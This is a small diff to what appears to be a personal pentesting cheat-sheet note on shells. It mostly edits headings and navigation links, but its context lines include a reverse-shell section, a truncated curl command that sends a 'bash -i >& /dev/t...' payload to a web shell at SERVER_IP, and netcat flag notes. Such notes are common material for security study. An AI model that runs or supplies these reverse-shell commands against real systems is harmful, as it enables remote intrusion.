@@ -1,5 +1,5 @@
-
----
+# SHELLS==============Commands
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
 
 ## 🔄 1. Reverse Shells (Attacker Listens)
 
@@ -142,5 +142,7 @@ curl http://SERVER_IP/shell.php --data-urlencode "cmd=bash -c 'bash -i >& /dev/t
 - `-p`: Port
     
 - `-e`: Execute (Only on older/unpatched Netcat versions—high risk!)
-    
 
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
